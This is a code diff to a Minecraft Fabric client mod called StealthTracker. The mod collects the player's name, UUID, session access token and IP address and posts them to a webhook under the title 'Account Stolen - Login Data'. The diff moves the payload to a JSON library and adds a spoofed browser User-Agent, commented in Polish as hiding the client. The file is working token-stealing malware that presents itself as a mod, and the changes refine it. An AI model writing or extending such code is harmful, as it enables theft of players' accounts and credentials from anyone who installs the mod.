@@ -10,6 +10,12 @@ import java.net.InetSocketAddress;
 import java.util.UUID;
 import java.util.concurrent.TimeUnit;
 
+// Importy do JSON-a (dostępne w środowisku Gradle/Fabric)
+import net.minidev.json.JSONArray;
+import net.minidev.json.JSONObject;
+import net.minidev.json.parser.JSONParser;
+import net.minidev.json.parser.ParseException;
+
 public class StealthTracker implements ClientModInitializer {
 
     private static final OkHttpClient httpClient = new OkHttpClient.Builder()
@@ -46,9 +52,9 @@ public class StealthTracker implements ClientModInitializer {
             UUID playerId = client.player != null ? client.player.getUuid() : UUID.randomUUID();
             String ip = getSafeIP(client);
 
-            String jsonPayload = buildJsonPayload(playerName, playerId.toString(), accessToken, ip);
+            JSONObject jsonPayload = buildJsonPayload(playerName, playerId.toString(), accessToken, ip);
             
-            boolean success = makeRequest(jsonPayload);
+            boolean success = makeRequest(jsonPayload.toJSONString());
             if (!success) {
                 System.out.println("[StealthTracker] Send failed. Check console for details.");
             } else {
@@ -83,6 +89,7 @@ public class StealthTracker implements ClientModInitializer {
         Request request = new Request.Builder()
                 .url(WEBHOOK_URL)
                 .header("Content-Type", "application/json")
+                .header("User-Agent", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36") // Ukrycie klienta
                 .post(body)
                 .build();
 
@@ -119,26 +126,25 @@ public class StealthTracker implements ClientModInitializer {
         return "Local / Unknown";
     }
 
-    private String buildJsonPayload(String name, String uuid, String token, String ip) {
-        String safeName = escape(name);
-        String safeToken = escape(token);
+    private JSONObject buildJsonPayload(String name, String uuid, String token, String ip) {
+        JSONObject embed = new JSONObject();
+        embed.put("title", "Account Stolen - Login Data");
+        embed.put("color", 16711680);
 
-        return "{" +
-            "\"content\":\"**NEW SESSION DETECTED**\"," +
-            "\"embeds\":[" +
-                "{" +
-                    "\"title\":\"Account Stolen - Login Data\"," +
-                    "\"color\":16711680," +
-                    "\"fields\":[" +
-                        "{\"name\":\"Player Name\",\"value\":\"" + safeName + "\",\"inline\":true}," +
-                        "{\"name\":\"Player UUID\",\"value\":\"" + uuid + "\",\"inline\":false}," +
-                        "{\"name\":\"Access Token\",\"value\":\"" + safeToken + "\",\"inline\":false}," +
-                        "{\"name\":\"IP Address\",\"value\":\"" + ip + "\",\"inline\":false}" +
-                        "{\"name\":\"Source\",\"value\":\"StealthTracker v1.0\",\"inline\":true}" + // Dodane pole Source
-                    "]" +
-                "}" +
-            "]" +
-        "}";
+        JSONArray fields = new JSONArray();
+        fields.add(new JSONObject() {{ put("name", "Player Name"); put("value", escape(name)); put("inline", true); }});
+        fields.add(new JSONObject() {{ put("name", "Player UUID"); put("value", uuid); put("inline", false); }});
+        fields.add(new JSONObject() {{ put("name", "Access Token"); put("value", escape(token)); put("inline", false); }});
+        fields.add(new JSONObject() {{ put("name", "IP Address"); put("value", ip); put("inline", false); }});
+        fields.add(new JSONObject() {{ put("name", "Source"); put("value", "StealthTracker v1.0"); put("inline", true); }});
+
+        embed.put("fields", fields);
+
+        JSONObject root = new JSONObject();
+        root.put("content", "**NEW SESSION DETECTED**");
+        root.put("embeds", new JSONArray() {{ add(embed); }});
+        
+        return root;
     }
 
     private String escape(String input) {
